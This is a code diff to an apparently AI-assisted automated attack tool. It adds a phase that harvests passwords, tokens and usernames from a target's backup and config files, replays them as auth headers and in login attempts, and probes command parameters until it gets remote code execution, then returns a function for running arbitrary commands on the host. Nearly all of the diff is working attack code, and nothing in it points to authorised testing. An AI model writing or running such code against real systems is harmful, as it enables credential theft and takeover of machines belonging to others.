@@ -94,7 +94,7 @@ async def scan_endpoints(target, port):
         try:
             st, body, _ = await _http_request(target, port, path, timeout=3)
             if st == 200 and len(body) > 10:
-                live[path] = {'status': st, 'size': len(body), 'body_sample': body[:300]}
+                live[path] = {'status': st, 'size': len(body), 'body_sample': body[:500]}
         except:
             pass
     return live
@@ -533,6 +533,148 @@ async def run_attack(target, port, meta, distiller, use_ai=True, cycle_num=0):
                 if st == 200 and len(body) > 20 and '404' not in body:
                     # Header opened the endpoint but no RCE yet — try more params
                     pass
+
+    # ── PHASE 7: CREDENTIAL EXTRACTION + TOKEN CHAINING ──
+    # Look for secrets in backup files, configs, and response bodies
+    s('Extracting credentials from discovered content...', '96')
+    secrets = {
+        'passwords': [],
+        'tokens': [],
+        'usernames': [],
+        'api_keys': [],
+    }
+
+    import re
+    for ep, info in live.items():
+        body = info.get('body_sample', '') if isinstance(info, dict) else str(info)
+        # Extract passwords
+        for match in re.findall(r'(?:pass(?:word)?|pwd|secret|key)\s*[=:]\s*["\']?([^\s"\'<>;]+)', body, re.IGNORECASE):
+            if len(match) > 3 and match not in ('null', 'none', 'undefined', 'empty'):
+                secrets['passwords'].append(match)
+                s(f'  SECRET: password "{match[:20]}" from {ep}', '93')
+        # Extract tokens / API keys
+        for match in re.findall(r'(?:token|api.?key|secret.?key|auth)\s*[=:]\s*["\']?([a-zA-Z0-9_\-]{8,})', body, re.IGNORECASE):
+            secrets['tokens'].append(match)
+            s(f'  SECRET: token "{match[:25]}" from {ep}', '93')
+        # Extract usernames
+        for match in re.findall(r'(?:user(?:name)?|login|admin)\s*[=:]\s*["\']?([a-zA-Z0-9_\-]{3,})', body, re.IGNORECASE):
+            if match.lower() not in ('true', 'false', 'null', 'none', 'required'):
+                secrets['usernames'].append(match)
+
+    # Also fetch full bodies of promising endpoints
+    for ep in [e for e in live if 'backup' in e.lower() or 'config' in e.lower() or '.bak' in e.lower()]:
+        try:
+            st, full_body, _ = await _http_request(target, port, ep, timeout=5)
+            for match in re.findall(r'(?:pass(?:word)?|pwd|secret|key|token)\s*[=:]\s*["\']?([^\s"\'<>;]+)', full_body, re.IGNORECASE):
+                if len(match) > 3 and match not in secrets['passwords'] + secrets['tokens']:
+                    if 'key' in match.lower() or len(match) > 10:
+                        secrets['tokens'].append(match)
+                        s(f'  SECRET: token "{match[:25]}" from {ep}', '93')
+                    else:
+                        secrets['passwords'].append(match)
+                        s(f'  SECRET: password "{match[:20]}" from {ep}', '93')
+            for match in re.findall(r'(?:user(?:name)?|login|admin)\s*[=:]\s*["\']?([a-zA-Z0-9_@\-]{3,})', full_body, re.IGNORECASE):
+                if match.lower() not in ('true', 'false', 'null', 'none', 'required') and match not in secrets['usernames']:
+                    secrets['usernames'].append(match)
+                    s(f'  SECRET: username "{match}" from {ep}', '93')
+        except:
+            pass
+
+    # Try token-based auth on endpoints that returned "Unauthorized" or need auth
+    if secrets['tokens']:
+        s(f'Trying {len(secrets["tokens"])} extracted tokens as auth headers...', '96')
+        token_endpoints = [e for e in live if 'cgi-bin' in e or 'api' in e or 'panel' in e or 'admin' in e]
+        for ep in token_endpoints:
+            for token in secrets['tokens']:
+                for header_name in ['X-Auth-Token', 'Authorization', 'X-Token', 'X-API-Key']:
+                    if header_name == 'Authorization':
+                        hdrs = {header_name: f'Bearer {token}'}
+                    else:
+                        hdrs = {header_name: token}
+                    for param in ['action', 'cmd', 'c', 'exec', 'command']:
+                        rce, st, body = await try_header_endpoint(target, port, ep, hdrs, param, 'id')
+                        if rce:
+                            s(f'RCE! Token auth on {ep} + {header_name}:{token[:15]}... + {param}=id', '91')
+                            elapsed = time.time() - start
+                            auth_spec = meta.specialists['auth']
+                            auth_spec.specialty_knowledge['working_header'] = hdrs
+                            auth_spec.specialty_knowledge['hidden_endpoint'] = ep
+                            auth_spec.success_history.append(True)
+                            cmdi = meta.specialists['cmdi']
+                            state = cmdi.get_specialist_state_key(ctx)
+                            cmdi.update_q_value(state, 'semicolon_inject', 10.0, state)
+                            def _mk_tok(t, p, e, pa, h):
+                                async def fn(cmd):
+                                    enc = urllib.parse.quote(cmd)
+                                    await _http_request(t, p, f'{e}?{pa}={enc}', timeout=5, headers=h)
+                                return fn
+                            return {
+                                'time': elapsed, 'specialist': 'auth+cmdi',
+                                'technique': f'token_auth({header_name})',
+                                'param': param, 'endpoint': ep, 'steps': step[0],
+                                'chain': f'cred_extract -> token:{token[:15]}... -> {header_name} -> cmdi:direct({param}) on {ep}',
+                                'auth_bypass': f'{ep} + {header_name}:{token[:15]}',
+                                'exec_fn': _mk_tok(target, port, ep, param, hdrs),
+                                'ai_plan': ai_plan,
+                            }
+
+    # Try POST login with extracted creds
+    if secrets['passwords'] and secrets['usernames']:
+        s(f'Trying credential login ({len(secrets["usernames"])} users x {len(secrets["passwords"])} passwords)...', '96')
+        login_endpoints = [e for e in live if 'auth' in e.lower() or 'login' in e.lower()]
+        # Also check common login paths
+        for extra in ['/cgi-bin/auth', '/api/login', '/auth', '/login']:
+            if extra not in login_endpoints:
+                login_endpoints.append(extra)
+
+        for ep in login_endpoints:
+            for username in secrets['usernames'][:5]:
+                for password in secrets['passwords'][:5]:
+                    try:
+                        post_body = f'username={urllib.parse.quote(username)}&password={urllib.parse.quote(password)}'
+                        st, body, hdrs = await _http_request(target, port, ep, method='POST',
+                                                              body=post_body, timeout=5,
+                                                              headers={'Content-Type': 'application/x-www-form-urlencoded'})
+                        if st == 200 and ('token' in body.lower() or 'ok' in body.lower() or 'success' in body.lower()):
+                            s(f'  LOGIN SUCCESS: {ep} with {username}:{password[:10]}...', '92')
+                            # Extract token from response
+                            for tok_match in re.findall(r'"token"\s*:\s*"([^"]+)"', body):
+                                if tok_match not in secrets['tokens']:
+                                    secrets['tokens'].append(tok_match)
+                                    s(f'  GOT TOKEN: {tok_match[:25]}', '92')
+
+                            # Now try the token on all endpoints
+                            for tok in secrets['tokens']:
+                                for target_ep in [e for e in live if 'panel' in e.lower() or 'admin' in e.lower() or 'cgi-bin' in e.lower()]:
+                                    for hdr_name in ['X-Auth-Token', 'Authorization', 'X-Token']:
+                                        hdr = {hdr_name: tok} if hdr_name != 'Authorization' else {hdr_name: f'Bearer {tok}'}
+                                        for param in ['action', 'cmd', 'c', 'exec']:
+                                            rce, st2, body2 = await try_header_endpoint(target, port, target_ep, hdr, param, 'id')
+                                            if rce:
+                                                s(f'RCE! Login -> token -> {target_ep} + {hdr_name} + {param}=id', '91')
+                                                elapsed = time.time() - start
+                                                auth_spec = meta.specialists['auth']
+                                                auth_spec.specialty_knowledge['working_header'] = hdr
+                                                auth_spec.specialty_knowledge['hidden_endpoint'] = target_ep
+                                                auth_spec.specialty_knowledge['login_creds'] = f'{username}:{password}'
+                                                auth_spec.specialty_knowledge['login_endpoint'] = ep
+                                                auth_spec.success_history.append(True)
+                                                def _mk_cred(t, p, e, pa, h):
+                                                    async def fn(cmd):
+                                                        enc = urllib.parse.quote(cmd)
+                                                        await _http_request(t, p, f'{e}?{pa}={enc}', timeout=5, headers=h)
+                                                    return fn
+                                                return {
+                                                    'time': elapsed, 'specialist': 'auth+cmdi',
+                                                    'technique': 'credential_chain',
+                                                    'param': param, 'endpoint': target_ep, 'steps': step[0],
+                                                    'chain': f'backup_creds({username}) -> login({ep}) -> token({tok[:15]}) -> {hdr_name} -> cmdi({param}) on {target_ep}',
+                                                    'auth_bypass': f'{target_ep} + {hdr_name}:{tok[:15]}',
+                                                    'exec_fn': _mk_cred(target, port, target_ep, param, hdr),
+                                                    'ai_plan': ai_plan,
+                                                }
+                    except:
+                        pass
 
     s(f'No RCE after {step[0]} steps', '91')
     return None
